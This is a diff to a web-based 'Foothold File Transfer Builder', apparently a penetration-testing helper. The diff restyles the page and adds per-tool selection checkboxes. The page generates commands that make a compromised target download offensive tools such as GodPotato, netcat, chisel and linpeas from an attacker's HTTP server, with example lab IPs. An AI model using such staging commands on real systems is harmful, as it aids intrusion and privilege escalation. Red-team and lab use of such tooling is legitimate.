@@ -6,38 +6,42 @@
 <title>Foothold File Transfer Builder</title>
 <link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'%3E%3Ctext y='.9em' font-size='90'%3E%F0%9F%93%A5%3C/text%3E%3C/svg%3E">
 <style>
+  /* green-screen / phosphor terminal — black bg, green mono text in all modes */
   :root{
-    --bg:#f4f4f6; --bg-panel:#ffffff; --bg-card:#fafafa; --text:#1a1a1e; --text-dim:#6b6b73;
-    --border:#dcdce1; --accent:#3568d4; --accent-text:#ffffff; --danger:#c92a2a; --ok:#2f9e44;
-    --warn:#b8860b; --code-bg:#eef0f4; --shadow:0 1px 3px rgba(0,0,0,0.08);
+    --bg:#020803; --bg-panel:#03110a; --bg-card:#04160c; --text:#33ff66; --text-dim:#1f9e42;
+    --border:#0f7a2e; --accent:#33ff66; --accent-text:#020803; --danger:#ff5f56; --ok:#33ff66;
+    --warn:#ffd23f; --code-bg:#010a04; --shadow:0 0 6px rgba(51,255,102,.10);
   }
-  @media (prefers-color-scheme: dark){
-    :root:not([data-theme="light"]){
-      --bg:#16161a; --bg-panel:#1d1d22; --bg-card:#232329; --text:#e9e9ee; --text-dim:#9a9aa4;
-      --border:#333339; --accent:#6d93e8; --accent-text:#0e1116; --danger:#ff6b6b; --ok:#69db7c;
-      --warn:#e8c56d; --code-bg:#111114; --shadow:0 1px 3px rgba(0,0,0,0.4);
+  @media (prefers-color-scheme: light){
+    :root:not([data-theme="dark"]){
+      --bg:#eef7ef; --bg-panel:#ffffff; --bg-card:#f3fbf3; --text:#0a7a24; --text-dim:#3f8f55;
+      --border:#a6d6b2; --accent:#0a7a24; --accent-text:#ffffff; --danger:#c0271c; --ok:#0a7a24;
+      --warn:#8a6d00; --code-bg:#e6f2e7; --shadow:0 1px 3px rgba(0,0,0,.08);
     }
   }
   :root[data-theme="dark"]{
-    --bg:#16161a; --bg-panel:#1d1d22; --bg-card:#232329; --text:#e9e9ee; --text-dim:#9a9aa4;
-    --border:#333339; --accent:#6d93e8; --accent-text:#0e1116; --danger:#ff6b6b; --ok:#69db7c;
-    --warn:#e8c56d; --code-bg:#111114; --shadow:0 1px 3px rgba(0,0,0,0.4);
+    --bg:#020803; --bg-panel:#03110a; --bg-card:#04160c; --text:#33ff66; --text-dim:#1f9e42;
+    --border:#0f7a2e; --accent:#33ff66; --accent-text:#020803; --danger:#ff5f56; --ok:#33ff66;
+    --warn:#ffd23f; --code-bg:#010a04; --shadow:0 0 6px rgba(51,255,102,.10);
   }
   *{box-sizing:border-box;}
-  body{margin:0; background:var(--bg); color:var(--text); font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif; line-height:1.45;}
+  body{margin:0; background:var(--bg); color:var(--text); font-family:ui-monospace,Menlo,Consolas,"Courier New",monospace; line-height:1.45; text-shadow:0 0 2px rgba(51,255,102,.35);}
   header{padding:20px 24px 8px; max-width:1000px; margin:0 auto;}
   header h1{margin:0 0 6px; font-size:1.5rem;}
   header p{color:var(--text-dim); margin:0 0 6px; font-size:0.92rem;}
   main{max-width:1000px; margin:0 auto; padding:8px 24px 60px;}
   .theme-toggle{position:fixed; top:14px; right:16px; background:var(--bg-panel); border:1px solid var(--border); border-radius:6px; padding:6px 10px; cursor:pointer; color:var(--text); font-size:0.85rem;}
   button{font:inherit; cursor:pointer; border-radius:6px; border:1px solid var(--border); background:var(--bg-panel); color:var(--text); padding:7px 12px;}
-  button.primary{background:var(--accent); color:var(--accent-text); border-color:var(--accent);}
+  button.primary{background:var(--accent); color:var(--accent-text); border-color:var(--accent); font-weight:700;}
   button.danger{color:var(--danger); border-color:var(--danger);}
   button.small{padding:3px 8px; font-size:0.8rem;}
   .panel{background:var(--bg-panel); border:1px solid var(--border); border-radius:10px; padding:16px; margin-bottom:18px; box-shadow:var(--shadow);}
   .grid2{display:grid; grid-template-columns:1fr 1fr; gap:14px;}
   label{display:block; font-weight:600; font-size:0.85rem; margin:0 0 4px;}
-  input[type=text], input[type=number], select{width:100%; background:var(--bg-card); color:var(--text); border:1px solid var(--border); border-radius:6px; padding:8px 10px; font-size:0.9rem;}
+  input, input[type=text], input[type=number], select, textarea{background-color:var(--bg-card); color:var(--text); border:1px solid var(--border); border-radius:6px; padding:8px 10px; font-size:0.9rem; -webkit-text-fill-color:var(--text);}
+  input[type=text], input[type=number], select{width:100%;}
+  input::placeholder{color:var(--text-dim); opacity:.7;}
+  input[type=checkbox]{accent-color:var(--accent); width:16px; height:16px;}
   .hint{color:var(--text-dim); font-size:0.78rem; margin-top:3px;}
   .field{margin-bottom:12px;}
   .toolbar{display:flex; gap:10px; align-items:center; margin:6px 0 14px; flex-wrap:wrap;}
@@ -45,17 +49,16 @@
   table.ft th, table.ft td{border-bottom:1px solid var(--border); padding:6px 8px; text-align:left;}
   table.ft td input, table.ft td select{width:100%;}
   table.ft td.act{width:1%; white-space:nowrap;}
-  .os-win{color:#3568d4; font-weight:700;} .os-nix{color:#2f9e44; font-weight:700;}
   .step{background:var(--bg-panel); border:1px solid var(--border); border-radius:10px; padding:14px 16px; margin-bottom:16px; box-shadow:var(--shadow);}
-  .step h2{font-size:1rem; margin:0 0 8px;}
-  pre.cmd{background:var(--code-bg); border:1px solid var(--border); border-radius:6px; padding:10px; overflow-x:auto; font-family:ui-monospace,Menlo,Consolas,monospace; font-size:0.82rem; margin:6px 0; white-space:pre-wrap; word-break:break-word;}
+  .step h2{font-size:1rem; margin:0 0 8px; color:var(--accent);}
+  pre.cmd{background:var(--code-bg); border:1px solid var(--border); border-radius:6px; padding:10px; overflow-x:auto; font-family:inherit; font-size:0.82rem; margin:6px 0; white-space:pre-wrap; word-break:break-word; color:var(--text);}
   .copy-row{display:flex; justify-content:flex-end; gap:6px;}
-  .warn{background:rgba(184,134,11,.08); border:1px solid var(--warn); border-radius:8px; padding:8px 12px; font-size:0.82rem; margin:8px 0;}
+  .warn{background:rgba(255,210,63,.08); border:1px solid var(--warn); border-radius:8px; padding:8px 12px; font-size:0.82rem; margin:8px 0; color:var(--warn);}
   .status{display:none; margin:8px 0; padding:8px 12px; border-radius:8px; font-size:0.85rem;}
-  .status.error{display:block; background:rgba(201,42,42,.08); border:1px solid var(--danger); color:var(--danger);}
-  .status.ok{display:block; background:rgba(47,158,68,.08); border:1px solid var(--ok); color:var(--ok);}
+  .status.error{display:block; border:1px solid var(--danger); color:var(--danger);}
+  .status.ok{display:block; border:1px solid var(--ok); color:var(--ok);}
   .empty{color:var(--text-dim); font-style:italic;}
-  code{font-family:ui-monospace,Menlo,Consolas,monospace;}
+  code{font-family:inherit;}
   @media(max-width:720px){ .grid2{grid-template-columns:1fr;} }
 </style>
 </head>
@@ -117,16 +120,19 @@
 
   <section class="panel">
     <h2 style="margin-top:0;font-size:1.05rem">Tools</h2>
-    <p class="hint">Add tool names live — each row is a filename served on your HTTP root / SMB share. OS tags pick the right syntax; a tool only appears for the matching target OS.</p>
+    <p class="hint">Add tool names live — each row is a filename served on your HTTP root / SMB share. Tick the <strong>Incl.</strong> box per tool for the ones you need this run (All/None to bulk toggle); OS tags pick the right syntax and a tool only appears for the matching target OS.</p>
     <table class="ft" id="toolTable">
-      <thead><tr><th>Tool / filename</th><th>OS</th><th class="act"></th></tr></thead>
+      <thead><tr><th class="act">Incl.</th><th>Tool / filename</th><th>OS</th><th class="act"></th></tr></thead>
       <tbody id="toolBody"></tbody>
     </table>
     <div class="toolbar" style="margin-top:10px">
       <input id="newTool" type="text" placeholder="new tool filename (e.g. SharpHound.exe)" style="max-width:320px" />
       <select id="newToolOs" style="max-width:130px"><option value="windows">Windows</option><option value="linux">Linux</option></select>
       <button class="small" id="addTool" type="button">+ Add tool</button>
+      <button class="small" id="selAll" type="button">All</button>
+      <button class="small" id="selNone" type="button">None</button>
       <button class="small" id="resetTools" type="button">Reset defaults</button>
+      <span class="hint" id="selCount" style="margin-left:6px"></span>
     </div>
   </section>
 
@@ -146,31 +152,45 @@
     ["nc","linux"], ["chisel_linux_amd64","linux"], ["agent_linux_amd64","linux"], ["linpeas.sh","linux"],
     ["socat","linux"], ["pspy64","linux"], ["shell-upgrade.sh","linux"]
   ];
-  let tools = DEFAULT_TOOLS.map(([n,os]) => ({ n, os }));
+  let tools = DEFAULT_TOOLS.map(([n,os]) => ({ n, os, inc: true }));
 
   function renderTools() {
     $("toolBody").innerHTML = tools.map((t, i) => `
       <tr>
+        <td class="act"><input type="checkbox" data-idx="${i}" data-k="inc"${t.inc ? " checked" : ""} title="include in this run" /></td>
         <td><input value="${esc(t.n)}" data-idx="${i}" data-k="n" /></td>
         <td><select data-idx="${i}" data-k="os"><option value="windows"${t.os==="windows"?" selected":""}>Windows</option><option value="linux"${t.os==="linux"?" selected":""}>Linux</option></select></td>
         <td class="act"><button class="small danger" data-del="${i}" type="button">✕</button></td>
       </tr>`).join("");
     $("toolBody").querySelectorAll("input[data-k],select[data-k]").forEach((el) => {
-      el.addEventListener("input", () => { tools[+el.dataset.idx][el.dataset.k] = el.value; });
+      const ev = el.type === "checkbox" ? "change" : "input";
+      el.addEventListener(ev, () => {
+        tools[+el.dataset.idx][el.dataset.k] = el.type === "checkbox" ? el.checked : el.value;
+        updateSelCount();
+      });
     });
     $("toolBody").querySelectorAll("[data-del]").forEach((b) => {
       b.addEventListener("click", () => { tools.splice(+b.dataset.del, 1); renderTools(); });
     });
+    updateSelCount();
   }
+
+  function updateSelCount() {
+    const on = tools.filter((t) => t.inc).length;
+    const cnt = $("selCount"); if (cnt) cnt.textContent = `${on} of ${tools.length} selected`;
+  }
+
+  $("selAll").addEventListener("click", () => { tools.forEach((t) => t.inc = true); renderTools(); });
+  $("selNone").addEventListener("click", () => { tools.forEach((t) => t.inc = false); renderTools(); });
 
   $("addTool").addEventListener("click", () => {
     const n = $("newTool").value.trim();
     if (!n) return;
-    tools.push({ n, os: $("newToolOs").value });
+    tools.push({ n, os: $("newToolOs").value, inc: true });
     $("newTool").value = "";
     renderTools();
   });
-  $("resetTools").addEventListener("click", () => { tools = DEFAULT_TOOLS.map(([n,os]) => ({ n, os })); renderTools(); });
+  $("resetTools").addEventListener("click", () => { tools = DEFAULT_TOOLS.map(([n,os]) => ({ n, os, inc: true })); renderTools(); });
   renderTools();
 
   const setStatus = (m, k) => { const s = $("status"); s.className = m ? "status " + k : "status"; s.textContent = m || ""; };
@@ -208,7 +228,7 @@
     const win = isWin;
     const url = (name) => `http://${atk}:${port}/${name}`;
     const path = (name) => isWin ? winPath(dir, name) : nixPath(dir, name);
-    const active = tools.filter((t) => t.os === os && t.n.trim());
+    const active = tools.filter((t) => t.os === os && t.n.trim() && t.inc);
 
     let html = "";
 
@@ -222,7 +242,7 @@
 
     // 2. Download (target pulls)
     if (!active.length) {
-      html += `<section class="step"><h2>2. Download tools</h2><p class="empty">No ${esc(os)} tools in the list — add some above.</p></section>`;
+      html += `<section class="step"><h2>2. Download tools</h2><p class="empty">No ${esc(os)} tools included — tick some Incl. boxes above.</p></section>`;
     } else {
       const lines = active.map((t) => win
         ? `Invoke-WebRequest -Uri "${url(t.n)}" -OutFile "${path(t.n)}"`
@@ -274,7 +294,7 @@ scp ./local_file kali@${tgt}:${win ? "C:\\\\Windows\\\\Temp\\\\" : "/tmp/"}`;
   $("loadExample").addEventListener("click", () => {
     $("atkIp").value = "192.168.45.161"; $("tgtIp").value = "192.168.45.200";
     $("tgtOs").value = "windows"; $("httpPort").value = "443"; $("remoteDir").value = "C:\\Windows\\Temp";
-    tools = [{n:"GodPotato-NET4.exe",os:"windows"},{n:"nc.exe",os:"windows"},{n:"agent_windows_amd64.exe",os:"windows"}];
+    tools = [{n:"GodPotato-NET4.exe",os:"windows",inc:true},{n:"nc.exe",os:"windows",inc:true},{n:"agent_windows_amd64.exe",os:"windows",inc:true}];
     renderTools(); generate();
   });
   $("clearBtn").addEventListener("click", () => {
